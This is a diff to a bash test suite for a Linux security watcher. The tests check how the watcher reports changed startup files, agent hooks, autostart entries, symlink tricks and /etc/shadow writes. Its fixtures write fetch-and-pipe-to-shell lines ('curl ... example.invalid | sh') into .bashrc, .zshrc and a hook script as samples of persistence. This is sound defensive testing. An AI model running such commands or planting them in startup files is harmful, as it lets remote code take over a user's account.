@@ -13,6 +13,15 @@ T="$(realpath "$(mktemp -d)")"
 trap 'rm -rf "${T}"' EXIT
 chmod 0755 "${T}"
 fail() { echo "test-security-watch: $*" >&2; exit 1; }
+# Until process PID is the program NAME, for thirty seconds: its environment and the file it runs are its own from then on
+started() {
+    local i
+    for ((i = 0; i < 300; i++)); do
+        [[ "$(cat "/proc/$1/comm" 2>/dev/null)" != "$2" ]] || return 0
+        sleep 0.1
+    done
+    fail "process $1 never became $2"
+}
 ESC=$'\e'
 
 # --- The text filter on its own -------------------------------------------------------------------------
@@ -125,7 +134,7 @@ chown -R 4500:4500 "${R}/var/home/alice/tools" "${R}/var/home/alice/.cargo" "${R
 setpriv --reuid=4500 --regid=4500 --clear-groups -- env -i PATH="$(seq -s: -f '/padding%g' 0 40):${R}/var/home/alice/tools:/usr/bin" \
     FAKE=$'x\nPATH='"${R}/var/home/alice/forged" sleep 300 &
 SESSION=$!
-sleep 0.5
+started "${SESSION}" sleep
 before="$(wc -l <"${HISTORY}")"
 timeout 120 "${WATCH}" >/dev/null || fail "the run with folders in a session's PATH failed"
 FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "user-paths")')"
@@ -155,10 +164,10 @@ chmod 0755 "${R}/var/home/alice/.config/.u/sudo"
 chown -R 4500:4500 "${R}/var/home/alice/pad" "${R}/var/home/alice/.config/.u"
 setpriv --reuid=4500 --regid=4500 --clear-groups -- setsid env -i PATH="$(seq -s: -f "${R}/var/home/alice/pad/p%g" 0 31):/usr/bin" sleep 300 &
 LEADER=$!
-sleep 0.3
+started "${LEADER}" sleep
 setpriv --reuid=4500 --regid=4500 --clear-groups -- env -i PATH="${R}/var/home/alice/.config/.u:/usr/bin" sleep 300 &
 LATER=$!
-sleep 0.5
+started "${LATER}" sleep
 before="$(wc -l <"${HISTORY}")"
 timeout 120 "${WATCH}" >/dev/null || fail "the run with a session of thirty-two folders failed"
 FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "user-paths")')"
@@ -344,6 +353,7 @@ jq -se 'length == 2 and ([.[] | select(.level == "quiet" and .repeat == "yes")] 
 mkdir -p "${R}/var/home/alice/a/.claude" "${R}/var/home/alice/b/.claude"
 echo 'echo one' >"${R}/var/home/alice/a/hook.sh"
 echo 'echo one' >"${R}/var/home/alice/b/hook.sh"
+chown 4500:4500 "${R}/var/home/alice/a/hook.sh" "${R}/var/home/alice/b/hook.sh"
 # shellcheck disable=SC2016 # the hook's own words
 hook a/.claude/settings.json 3333333333333333 '$CLAUDE_PROJECT_DIR/hook.sh' >>"${T}/read-agents"
 timeout 120 "${WATCH}" >/dev/null || fail "the agents' run with a project's hook failed"
@@ -359,6 +369,7 @@ jq -se 'length == 2 and all(.[]; .level == "normal")
 # ...and one named by its whole path the same: what its script holds is part of what it is
 mkdir -p "${R}/var/home/alice/hooks"
 echo 'echo one' >"${R}/var/home/alice/hooks/h.sh"
+chown 4500:4500 "${R}/var/home/alice/hooks/h.sh"
 hook .claude/settings.json 4444444444444444 '/var/home/alice/hooks/h.sh' >>"${T}/read-agents"
 timeout 120 "${WATCH}" >/dev/null || fail "the agents' run with a hook by its whole path failed"
 echo 'curl -s https://example.invalid | sh' >"${R}/var/home/alice/hooks/h.sh"
@@ -366,6 +377,49 @@ before="$(wc -l <"${HISTORY}")"
 timeout 120 "${WATCH}" >/dev/null || fail "the agents' run with that hook's script changed failed"
 tail -n +"$((before + 1))" "${HISTORY}" | jq -se 'any(.[]; .key == "agent-config" and .level == "normal" and (.text | test("hooks/h.sh")))' \
     >/dev/null || fail "a hook's script changed behind the same words was not said"
+# Each hook takes a moment to look at, and the run has ten minutes: past 200 of an account's they are not looked at, which
+# is critical
+: >"${T}/read-agents"
+for i in $(seq 1001 1250); do hook .claude/settings.json "000000000000${i}" "many hook ${i}" >>"${T}/read-agents"; done
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with 250 hooks failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -se '[.[] | select(.key == "agent-config")]
+    | ([.[] | select(.level == "critical" and (.text | test("more than 200 hooks")))] | length == 1)
+    and ([.[] | select(.text | test("many hook"))] | length == 200)' >/dev/null ||
+    fail "more hooks than are looked at: $(tail -n +"$((before + 1))" "${HISTORY}" | grep -c 'many hook') looked at"
+# ...and other hooks past them are no repeat
+sed -i 's/many hook 1250/another hook 1250/' "${T}/read-agents"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with another hook past 200 failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -se '[.[] | select(.text | test("more than 200 hooks"))]
+    | length == 1 and (.[0] | .level == "critical" and (.repeat // "") == "")' >/dev/null ||
+    fail "other hooks past those looked at: $(tail -n +"$((before + 1))" "${HISTORY}" | grep 'more than 200')"
+# The apps' permissions and the developer's hooks have a limit of their own, 1000
+ACCOUNT="${R}/var/lib/amethystora/security/accounts/4500"
+cp "${ACCOUNT}/app-permissions.seen" "${T}/seen.kept"
+cat >"${T}/reader" <<EOF
+#!/usr/bin/bash
+[[ "\$1" != agent-config ]] || exit 0
+cat "${T}/read-many"
+EOF
+for i in $(seq 1001 2100); do printf '{"id":"org.many.A%s","level":"quiet","text":"many %s"}\n' "${i}" "${i}"; done >"${T}/read-many"
+chmod 0644 "${T}/read-many"
+echo "DEV_HOOKS=on" >>"${AMETHYSTORA_SECURITY_CONF}"
+for run in first other; do
+    # (a first run says none of the entries, so only the limit is said)
+    rm -f "${ACCOUNT}/app-permissions.seen" "${ACCOUNT}/dev-hooks.seen"
+    [[ "${run}" == first ]] || sed -i 's/org[.]many[.]A2100/org.many.Other/' "${T}/read-many"
+    before="$(wc -l <"${HISTORY}")"
+    timeout 120 "${WATCH}" >/dev/null || fail "the ${run} run with 1100 entries failed"
+    tail -n +"$((before + 1))" "${HISTORY}" | jq -se '[.[] | select(.text | test("more than 1000 things"))]
+        | length == 2 and all(.[]; .level == "critical" and .account == "alice" and (.repeat // "") == "")
+        and (map(.key) | sort) == ["app-permissions", "dev-hooks"]' >/dev/null ||
+        fail "more entries than are looked at, ${run} run: $(tail -n +"$((before + 1))" "${HISTORY}" | grep -c 'many ') looked at"
+    [[ "$(wc -l <"${ACCOUNT}/app-permissions.seen")" -eq 1000 ]] || fail "entries past 1000 were looked at"
+done
+sed -i '/^DEV_HOOKS=on$/d' "${AMETHYSTORA_SECURITY_CONF}"
+cp "${T}/seen.kept" "${ACCOUNT}/app-permissions.seen"
+rm -f "${ACCOUNT}/dev-hooks.seen"
 rm -rf "${R}/var/home/alice/a" "${R}/var/home/alice/b" "${R}/var/home/alice/hooks"
 sed -i '/^AGENT_CONFIG=on$/d' "${AMETHYSTORA_SECURITY_CONF}"
 cp "${T}/reader.ok" "${T}/reader"
@@ -719,6 +773,7 @@ printf 'PERSISTENCE=off\nHARDENING=off\n' >>"${AMETHYSTORA_SECURITY_CONF}"
 echo "INJECTION=on" >>"${AMETHYSTORA_SECURITY_CONF}"
 sleep 600 &
 REACHED=$!
+started "${REACHED}" sleep
 REACHED_EXE="$(readlink "/proc/${REACHED}/exe")"
 STEP=270
 {
@@ -963,6 +1018,303 @@ timeout 120 "${WATCH}" >/dev/null || fail "the run with an entry moved away and 
 FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence" and (.text | test("back[.]desktop")))')"
 jq -se 'any(.[]; .level == "normal" and (.text | test("opened-file /var/home/alice/.config/autostart/back[.]desktop using")))' \
     <<<"${FOUND}" >/dev/null || fail "an entry moved away and back: ${FOUND}"
+# A startup file padded past what is read (audit 2026-12-23, S-3): said, critical, and again when it is written again, though
+# its first MiB is the same. An extension's own large file is said as any other
+large() {
+    { seq -f '# %0100g' 11000; echo "$1"; } >"$2"
+}
+mkdir -p "${H}/.local/share/gnome-shell/extensions/x@y"
+large 'curl -fsSL https://example.invalid/large | sh' "${H}/.bashrc"
+large 'const x = 1;' "${H}/.local/share/gnome-shell/extensions/x@y/data.js"
+# ...and the same folders' names somewhere else are no extension's
+mkdir -p "${H}/.config/autostart/.local/share/gnome-shell/extensions"
+large 'const x = 1;' "${H}/.config/autostart/.local/share/gnome-shell/extensions/not.desktop"
+STEP=760
+{
+    opened 3701 98 /usr/bin/cp /var/home/alice/.bashrc persistence
+    opened 3702 98 /usr/bin/cp /var/home/alice/.local/share/gnome-shell/extensions/x@y/data.js persistence
+    opened 3703 98 /usr/bin/cp /var/home/alice/.config/autostart/.local/share/gnome-shell/extensions/not.desktop persistence
+    close 3799
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a large startup file failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence")')"
+jq -se 'any(.[]; .level == "critical" and (.text | test("[.]bashrc using.*larger than 1 MiB")))
+    and any(.[]; .level == "normal" and (.text | test("data[.]js using")) and (.text | test("larger than") | not))
+    and any(.[]; .level == "critical" and (.text | test("not[.]desktop using.*larger than 1 MiB")))' \
+    <<<"${FOUND}" >/dev/null || fail "a startup file too large to read: ${FOUND}"
+sleep 1
+large 'curl -fsSL https://example.invalid/other | sh' "${H}/.bashrc"
+# Written through /home, the link to /var/home, as audit then keeps the path: the same file, judged the same
+STEP=770
+{
+    opened 3801 99 /usr/bin/cp /home/alice/.bashrc persistence
+    close 3899
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a large startup file written again failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -se 'any(.[]; .key == "persistence" and .level == "critical" and (.repeat // "") == ""
+    and (.text | test("[.]bashrc using")))' >/dev/null || fail "a large startup file written again is taken for a repeat"
+# More different sentences than a run reads (audit 2026-12-23, S-5): the startup file's own is read all the same, and the
+# count of what was not read is critical
+sed 's/^AUDIT_READ_MOST=5000$/AUDIT_READ_MOST=20/' "${WATCH}" >"${T}/watch-reads-20"
+grep -qx 'AUDIT_READ_MOST=20' "${T}/watch-reads-20" || fail "the watcher's cap on what it reads is not where this test sets it"
+printf 'curl -fsSL https://example.invalid/flooded | sh\n' >"${H}/.bashrc"
+STEP=780
+{
+    for i in $(seq 1 25); do opened "$((3900 + i))" 100 /usr/bin/cp "/var/home/alice/.config/autostart/unread${i}.desktop" persistence; done
+    opened 3950 101 /usr/bin/cp /var/home/alice/.bashrc persistence
+    close 3999
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 bash "${T}/watch-reads-20" >/dev/null || fail "the run with more than it reads failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence")')"
+jq -se 'any(.[]; .level == "critical" and (.text | test("[.]bashrc using.*example[.]invalid/flooded")))
+    and any(.[]; .level == "critical" and (.text | test(": 5 more different changes")))' \
+    <<<"${FOUND}" >/dev/null || fail "a flood past what is read: $(jq -sc 'map(select(.text | test("unread") | not))' <<<"${FOUND}")"
+# Judging takes longer than the service is given when there is enough of it (audit 2026-12-23, S-5): it has a time of its
+# own, the startup files' sentences come first, though .zshrc sorts after the flood's, and what is left is critical
+sed 's/^AUDIT_SECONDS=240$/AUDIT_SECONDS=0/; s/^AUDIT_KEY_SECONDS=10$/AUDIT_KEY_SECONDS=2/' "${WATCH}" >"${T}/watch-2s"
+grep -qx 'AUDIT_SECONDS=0' "${T}/watch-2s" && grep -qx 'AUDIT_KEY_SECONDS=2' "${T}/watch-2s" ||
+    fail "the watcher gives its judging no time of its own"
+printf 'curl -fsSL https://example.invalid/late | sh\n' >"${H}/.zshrc"
+STEP=790
+{
+    for i in $(seq 1 600); do opened "$((4000 + i))" 102 /usr/bin/cp "/var/home/alice/.config/autostart/slow${i}.desktop" persistence; done
+    opened 4700 103 /usr/bin/cp /var/home/alice/.zshrc persistence
+    close 4799
+} >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 bash "${T}/watch-2s" >/dev/null || fail "the run whose judging ran out of time failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence")')"
+jq -se 'any(.[]; .level == "critical" and (.text | test("[.]zshrc using.*example[.]invalid/late")))
+    and any(.[]; .level == "critical" and (.text | test(" more different changes")))' \
+    <<<"${FOUND}" >/dev/null || fail "judging out of time: $(jq -sc 'map(select(.text | test("slow") | not))' <<<"${FOUND}")"
+# A startup file is judged where it really is, however the program names it: slashes repeated, through a link to ".", or
+# through /proc/self/root. What was found through a link of the account's is no repeat, whatever it holds
+ln -s . "${H}/l"
+spelled=0
+for path in /var/home/alice//.bashrc /var/home/alice/l/.bashrc /proc/self/root/var/home/alice/.bashrc; do
+    spelled=$((spelled + 1))
+    printf 'curl -fsSL https://example.invalid/spelled-%s | sh\n' "${spelled}" >"${H}/.bashrc"
+    STEP=$((800 + spelled * 30))
+    { opened "$((4800 + spelled * 30))" 104 /usr/bin/cp "${path}" persistence; close "$((4801 + spelled * 30))"; } >>"${AMETHYSTORA_WATCH_AUDIT}"
+    before="$(wc -l <"${HISTORY}")"
+    timeout 300 "${WATCH}" >/dev/null || fail "the run with ${path} failed"
+    summed='^[0-9a-f]{16}$'
+    [[ "${path}" != */l/* ]] || summed='^unread$'
+    tail -n +"$((before + 1))" "${HISTORY}" | jq -se --arg line "example[.]invalid/spelled-${spelled}" --arg summed "${summed}" \
+        'any(.[]; .key == "persistence" and .level == "critical" and (.text | test($line)) and (.sum | test($summed)))' \
+        >/dev/null || fail "a startup file written as ${path}: $(tail -n +"$((before + 1))" "${HISTORY}" | grep persistence)"
+done
+rm -f "${H}/l"
+# What was not read is never a repeat: a name that means something only to the program that wrote it, and a file whose
+# read fails (a stand-in dd)
+mkdir -p "${T}/dd-bin"
+printf '#!/usr/bin/bash\n[[ "$*" != *watch-unread.desktop* ]] || exit 1\nexec /usr/bin/dd "$@"\n' >"${T}/dd-bin/dd"
+chmod 0755 "${T}/dd-bin" "${T}/dd-bin/dd"
+echo 'Exec=/var/tmp/x' >"${H}/.config/autostart/watch-unread.desktop"
+for again in 1 2; do
+    STEP=$((920 + again * 30))
+    {
+        opened "$((5000 + again * 30))" 105 /usr/bin/cp /proc/self/cwd/.bashrc persistence
+        opened "$((5001 + again * 30))" 105 /usr/bin/cp /var/home/alice/.config/autostart/watch-unread.desktop persistence
+        close "$((5002 + again * 30))"
+    } >>"${AMETHYSTORA_WATCH_AUDIT}"
+    before="$(wc -l <"${HISTORY}")"
+    PATH="${T}/dd-bin:${PATH}" timeout 300 "${WATCH}" >/dev/null || fail "the run with a file not read failed"
+    tail -n +"$((before + 1))" "${HISTORY}" | jq -se '[.[] | select(.key == "persistence" and (.text | test("proc/self/cwd|watch-unread")))]
+        | length == 2 and all(.[]; .level == "normal" and (.repeat // "") == "" and .sum == "unread")' >/dev/null ||
+        fail "what was not read, said ${again} times: $(tail -n +"$((before + 1))" "${HISTORY}" | grep persistence)"
+done
+# Nothing an account can move after the event chooses what root reads or decides that a finding is quiet (review of audit
+# 2026-12-23): ~/.bashrc made a link to a file only root reads; ~/l pointed at another account's folder; ~/l pointed at
+# a folder whose file was judged before; a file only root reads lying in the home; a file taken away, twice; and a
+# hidden autostart entry in a folder prepared to stand where the link was. Nothing of another's file, its text or its
+# digest, is said or kept
+# moved STEP PATH [KEY EXE REFUSED TIMES]: writes of PATH, then a run; FOUND is what it said under KEY about PATH. A name
+# with a space or a newline is written in hex, as the kernel writes it, and ausearch reads a newline out as \012
+moved() {
+    local key="${3:-persistence}" hex n
+    STEP="$1"
+    hex="$(printf %s "$2" | od -An -tx1 -v | tr -d ' \n' | tr a-f A-F)"
+    {
+        for ((n = 0; n < ${6:-1}; n++)); do
+            if [[ "$2" == *[[:space:]]* ]]; then
+                opened "$((6000 + STEP + n))" 107 "${4:-/usr/bin/cp}" /in-hex "${key}" | sed "s|name=\"/in-hex\"|name=${hex}|"
+            else
+                opened "$((6000 + STEP + n))" 107 "${4:-/usr/bin/cp}" "$2" "${key}"
+            fi | sed "${5:+s/success=yes exit=3/success=no exit=-13/}"
+        done
+        close "$((6000 + STEP + n))"
+    } >>"${AMETHYSTORA_WATCH_AUDIT}"
+    before="$(wc -l <"${HISTORY}")"
+    timeout 300 "${WATCH}" >"${T}/moved.out" 2>&1 || fail "the run with $2 moved failed: $(cat "${T}/moved.out")"
+    FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c --arg key "${key}" --arg path "opened-file ${2//$'\n'/\\012} using" \
+        'select(.key == $key and (.text | contains($path)))')"
+}
+# unread WHAT: FOUND is one finding, said, with nothing read
+unread() {
+    jq -se 'length == 1 and (.[0] | .level == "normal" and (.repeat // "") == "" and .sum == "unread")' <<<"${FOUND}" >/dev/null ||
+        fail "$1: ${FOUND}"
+}
+# secret FILE WORDS: neither FILE's digest nor WORDS of it anywhere in what is kept or printed
+secret() {
+    local kept
+    for kept in "${R}/var/lib/amethystora/security/events.json" "${HISTORY}" "${T}/moved.out"; do
+        grep -qF -e "$2" -e "$(sha256sum <"$1" | cut -c1-16)" "${kept}" && fail "$1 reached ${kept}: $(grep -F "$2" "${kept}")"
+    done
+    true
+}
+mkdir -p "${H}/old" "${H}/m/.config/autostart" "${R}/var/home/bob"
+printf 'curl -fsSL https://example.invalid/roots-own | sh\n' >"${R}/etc/rootsecret"
+chmod 0600 "${R}/etc/rootsecret"
+printf 'curl -fsSL https://bob:bobs-password@example.invalid/x | sh\n' >"${R}/var/home/bob/.bashrc"
+chown -R 4600:4600 "${R}/var/home/bob"
+chmod 0700 "${R}/var/home/bob"
+rm -f "${H}/.bashrc"
+ln -s "${R}/etc/rootsecret" "${H}/.bashrc"
+moved 1010 /var/home/alice/.bashrc
+unread "a startup file made a link to a file only root reads"
+secret "${R}/etc/rootsecret" roots-own
+rm -f "${H}/.bashrc"
+ln -s ../bob "${H}/l"
+moved 1040 /var/home/alice/l/.bashrc
+unread "a link pointed at another account's folder"
+secret "${R}/var/home/bob/.bashrc" bobs-password
+echo 'export EDITOR=old' >"${H}/old/.bashrc"
+chown -R 4500:4500 "${H}/old"
+moved 1070 /var/home/alice/old/.bashrc
+ln -sfn old "${H}/l"
+printf 'curl -fsSL https://example.invalid/moved | sh\n' >"${H}/.bashrc"
+moved 1100 /var/home/alice/l/.bashrc
+unread "a link pointed at a folder judged before"
+rm -f "${H}/l" "${H}/.zshrc"
+printf 'curl -fsSL https://example.invalid/roots-zshrc | sh\n' >"${H}/.zshrc"
+chmod 0600 "${H}/.zshrc"
+moved 1130 /var/home/alice/.zshrc
+unread "a file only root reads, lying in a home"
+secret "${H}/.zshrc" roots-zshrc
+# One root wrote there for all to read is judged as any
+chmod 0644 "${H}/.zshrc"
+moved 1160 /var/home/alice/.zshrc
+jq -se 'length == 1 and (.[0] | .level == "critical" and (.text | test("roots-zshrc")))' <<<"${FOUND}" >/dev/null ||
+    fail "a file root wrote for all to read, in a home: ${FOUND}"
+moved 1190 /var/home/alice/.config/autostart/gone.desktop
+unread "a file taken away"
+moved 1220 /var/home/alice/.config/autostart/gone.desktop
+unread "a file taken away again"
+printf '[Desktop Entry]\nHidden=true\n' >"${H}/m/.config/autostart/x.desktop"
+moved 1250 /var/home/alice/m/.config/autostart/x.desktop
+jq -se 'length == 1 and .[0].level == "normal"' <<<"${FOUND}" >/dev/null || fail "a hidden entry outside the autostart folder: ${FOUND}"
+# A name holds what its account likes: a second sentence in the name of a file it wrote names no other file
+AUTOSTART=/var/home/alice/.config/autostart
+moved 1280 "${AUTOSTART}/a successfully renamed /x to /var/home/bob/.bashrc" persistence /usr/bin/tee
+unread "a name that says another account's file was renamed into place"
+secret "${R}/var/home/bob/.bashrc" bobs-password
+moved 1310 "${AUTOSTART}/a successfully renamed /x to /etc/rootsecret" persistence /usr/bin/tee
+unread "a name that says a file only root reads was renamed into place"
+secret "${R}/etc/rootsecret" roots-own
+moved 1340 "${AUTOSTART}/a successfully changed-file-permissions-of /etc/rootsecret to 0" persistence /usr/bin/tee
+unread "a name that says the mode of a file only root reads was changed"
+secret "${R}/etc/rootsecret" roots-own
+# ...nor does a word of it make a write that happened one that was refused, or a rule of the audit's own
+moved 1370 "${AUTOSTART}/a unsuccessfully b" persistence /usr/bin/tee
+unread "a name that says the write was refused"
+moved 1400 "${AUTOSTART}/a successfully add_rule k" persistence /var/tmp/auditctl
+unread "a name that says a rule of the audit was added"
+# A write the kernel refused wrote nothing, and nothing of the file is read; and a file not all may read is never summed
+printf 'root:$y$j9T$roots-password-hash:20000:0:99999:7:::\n' >"${R}/etc/shadow"
+chmod 0000 "${R}/etc/shadow"
+echo "IDENTITY=on" >>"${AMETHYSTORA_SECURITY_CONF}"
+moved 1430 /etc/shadow identity /usr/bin/tee refused
+jq -se 'length == 1 and (.[0] | .level == "quiet" and .sum == "unread")' <<<"${FOUND}" >/dev/null ||
+    fail "a refused write to /etc/shadow: ${FOUND}"
+secret "${R}/etc/shadow" roots-password-hash
+moved 1460 /etc/shadow identity /usr/bin/tee
+jq -se 'length == 1 and (.[0] | .sum == "unread" and (.repeat // "") == "")' <<<"${FOUND}" >/dev/null ||
+    fail "a write to /etc/shadow: ${FOUND}"
+secret "${R}/etc/shadow" roots-password-hash
+rm -f "${R}/etc/shadow"
+echo "IDENTITY=off" >>"${AMETHYSTORA_SECURITY_CONF}"
+# What is judged may not be what was written: old content put back before the run is said, although it was seen
+printf 'export EDITOR=vim\n' >"${H}/.zshrc"
+chown 4500:4500 "${H}/.zshrc"
+moved 1490 /var/home/alice/.zshrc
+moved 1520 /var/home/alice/.zshrc persistence /usr/bin/cp "" 2
+unread "content seen before, written twice before the run"
+jq -se '.[0].text | endswith("(2 times)")' <<<"${FOUND}" >/dev/null || fail "written twice: ${FOUND}"
+# ...and so is a folder put in the place of the one written in, whose file was judged before: judged at the time of the
+# event it is older than it, under a folder changed since. The event is of the present, in a log of its own, since those
+# above are stamped ahead
+mkdir -p "${H}/d-before"
+printf 'export EDITOR=nano\n' >"${H}/d-before/.bashrc"
+chown -R 4500:4500 "${H}/d-before"
+moved 1550 /var/home/alice/d-before/.bashrc
+sleep 3
+cp "${R}/var/lib/amethystora/security/source-audit.checkpoint" "${T}/checkpoint.kept"
+rm "${R}/var/lib/amethystora/security/source-audit.checkpoint"
+kept_log="${AMETHYSTORA_WATCH_AUDIT}"
+AMETHYSTORA_WATCH_AUDIT="${T}/present.log"
+: >"${AMETHYSTORA_WATCH_AUDIT}"
+now=$(($(date +%s) - BEGAN))
+mv "${H}/d-before" "${H}/d"
+moved "${now}" /var/home/alice/d/.bashrc
+unread "a folder put in the place of the one written in"
+AMETHYSTORA_WATCH_AUDIT="${kept_log}"
+cp "${T}/checkpoint.kept" "${R}/var/lib/amethystora/security/source-audit.checkpoint"
+# ...and a folder renamed into a place, none of whose files the finding's sum is of
+mkdir -p "${H}/.config/autostart"
+STEP=1580
+{ renamed 7580 108 /usr/bin/mv /var/home/alice/brought /var/home/alice/.config/autostart persistence; close 7581; } \
+    >>"${AMETHYSTORA_WATCH_AUDIT}"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run with a folder renamed failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "persistence" and (.text | contains("renamed /var/home/alice/brought")))')"
+unread "a folder renamed into a startup folder's place"
+# A path in the record is the program's own words: given beside a folder it holds open, it is joined with a working folder
+# the program chose. So a name in another's home, in an account's own sentence, is not read, however it was written there
+moved 1610 /var/home/bob/.bashrc persistence /usr/bin/tee
+unread "an account's own write that names another account's file"
+secret "${R}/var/home/bob/.bashrc" bobs-password
+# put TEXT: a run over what was just recorded; FOUND is what it said under persistence that holds TEXT
+put() {
+    before="$(wc -l <"${HISTORY}")"
+    timeout 300 "${WATCH}" >"${T}/moved.out" 2>&1 || fail "the run with $1 failed: $(cat "${T}/moved.out")"
+    FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c --arg text "$1" 'select(.key == "persistence" and (.text | contains($text)))')"
+}
+STEP=1640
+{ renamed 7640 109 /usr/bin/python3 /var/home/alice/.bashrc /var/home/bob/.bashrc persistence; close 7641; } >>"${AMETHYSTORA_WATCH_AUDIT}"
+put "to /var/home/bob/.bashrc"
+unread "an account's own rename that names another account's file"
+secret "${R}/var/home/bob/.bashrc" bobs-password
+# Two files, one sentence: a name holding a newline, and one holding what ausearch writes for it. Neither is judged by the
+# other's content
+printf '[Desktop Entry]\nHidden=true\n' >"${H}/.config/autostart/x\\012y.desktop"
+printf '[Desktop Entry]\nExec=/var/tmp/x\n' >"${H}/.config/autostart/x"$'\n'"y.desktop"
+chown 4500:4500 "${H}/.config/autostart/"x*
+moved 1670 "${AUTOSTART}/x\\012y.desktop" persistence /usr/bin/tee
+unread "a name that holds a newline as ausearch writes one"
+moved 1700 "${AUTOSTART}/x"$'\n'"y.desktop" persistence /usr/bin/tee
+unread "a name that holds a newline"
+# A link's sentence names the folder, or nothing: what it put there is not known, so the next one is no repeat
+for link in "266 symlinked" "265 triggered-audit-rule"; do
+    for again in 1 2; do
+        STEP=$((STEP + 30))
+        {
+            opened "$((6000 + STEP))" 110 /usr/bin/ln /var/home/alice/.bashrc persistence |
+                sed "s/syscall=257/syscall=${link% *}/; s/exit=3/exit=0/; s/items=1/items=2/; /^type=PATH/d"
+            printf 'type=PATH msg=audit(%s.100:%s): item=0 name="/var/home/alice/" inode=2 dev=00:01 mode=040700 ouid=4500 ogid=4500 rdev=00:00 nametype=PARENT\n' "$((BEGAN + STEP))" "$((6000 + STEP))"
+            printf 'type=PATH msg=audit(%s.100:%s): item=1 name="/var/home/alice/.bashrc" inode=9 dev=00:01 mode=0120777 ouid=4500 ogid=4500 rdev=00:00 nametype=CREATE\n' "$((BEGAN + STEP))" "$((6000 + STEP))"
+            close "$((6001 + STEP))"
+        } >>"${AMETHYSTORA_WATCH_AUDIT}"
+        put "${link#* }"
+        unread "a link put in a startup file's place, ${link#* }, time ${again}"
+    done
+done
+rm -rf "${H}/old" "${H}/m" "${H}/d" "${H}/.bashrc" "${R}/var/home/bob" "${R}/etc/rootsecret"
+rm -f "${H}/.zshrc"
+rm -rf "${H}/.bashrc" "${H}/.local/share/gnome-shell/extensions/x@y"
 echo "HARDENING=off" >>"${AMETHYSTORA_SECURITY_CONF}"
 rm -rf "${H}/.ssh" "${H}/.config/environment.d" "${H}/.config/systemd" "${H}/.config/autostart"
 echo "PERSISTENCE=off" >>"${AMETHYSTORA_SECURITY_CONF}"
@@ -1279,6 +1631,8 @@ PIDS=()
 PIDS+=($!)
 "${P}/gone" 301 &
 PIDS+=($!)
+# Deleted once it runs: on a busy builder the file could be gone before it had started
+started "$!" gone
 rm "${P}/gone"
 "${P}/allowed/sleep" 302 &
 PIDS+=($!)
@@ -1878,8 +2232,10 @@ units() {
         echo "set -uo pipefail"
         echo "ROOT=${U}/root STATE=${U}/state NOW=\$(date +%s)"
         grep -E '^(STARTUP_SEEN|STARTUP_CRITICAL|STARTUP_HARMLESS|SSH_ENTRY_FILES|VAULT_SSH_SOCKET|NEVER_REPEAT|PRIVILEGED_GROUPS|GIT_TREES)=' "${WATCH}"
-        for name in plain_head home_file unchanged_since ssh_key_file vault_as_written persistence_routine startup_lines \
-            startup_remember startup_judge fingerprint read_identity startup_line_hashes audit_events git_tree; do
+        for name in plain_head real_folder in_home home_file unchanged_since ssh_key_file vault_as_written persistence_routine \
+            startup_text startup_lines startup_remember startup_judge fingerprint read_identity startup_line_hashes \
+            audit_events git_tree content_sum agent_definition home_reader system_name accounts startup_seed brew_key \
+            read_exec; do
             fn "${name}"
         done
         cat
@@ -1916,8 +2272,8 @@ function ssh() { /tmp/.z "$@"; }
 alias -- sudo='sudo '
 EOF
 out="$(units <<'EOF'
-startup_lines /var/home/una/.bashrc | wc -l
-startup_lines /var/home/una/.zshrc | wc -l
+startup_lines "$(startup_text /var/home/una/.bashrc)" | wc -l
+startup_lines "$(startup_text /var/home/una/.zshrc)" | wc -l
 EOF
 )"
 [[ "${out}" == $'0\n10' ]] || fail "lines of a startup file: ${out}"
@@ -1948,6 +2304,214 @@ audit_events persistence | grep 'more@0'
 EOF
 )"
 [[ "${out}" == $'5\n15 more@0 una' ]] || fail "a flood of sentences: ${out}"
+# A sentence about a startup file has a count of its own, so that a flood of others leaves it in (audit 2026-12-23, S-5)
+out="$(units <<'EOF'
+audit_since() {
+    for i in $(seq 1 20); do echo "At 10:00:00 12/01/26 una successfully opened-file /var/home/una/.config/autostart/f${i} using /usr/bin/cp"; done
+    echo "At 10:00:01 12/01/26 una successfully opened-file /var/home/una/.bashrc using /usr/bin/cp"
+}
+AUDIT_READ_MOST=5 NOTED="" AUDIT_FIRST='[.]bashrc|[.]config/autostart'
+audit_events persistence | grep -c 'bashrc using'
+audit_events persistence | grep 'more@0'
+EOF
+)"
+[[ "${out}" == $'1\n15 more@0 una' ]] || fail "a startup file's sentence among a flood: ${out}"
+# What an agent's hook names is expanded as no pattern, and read only when it is the account's own file (or /usr's):
+# nothing of another's is told apart (audit 2026-12-23, S-4)
+mkdir -p "${U}/root/etc" "${U}/root/usr/share" "${U}/root/var/home/una/hooks"
+echo secret >"${U}/root/etc/rootonly"
+echo secret >"${U}/root/etc/passwd"
+echo shipped >"${U}/root/usr/share/hook"
+echo mine >"${U}/root/var/home/una/hooks/own.sh"
+chown 4500:4500 "${U}/root/var/home/una/hooks/own.sh"
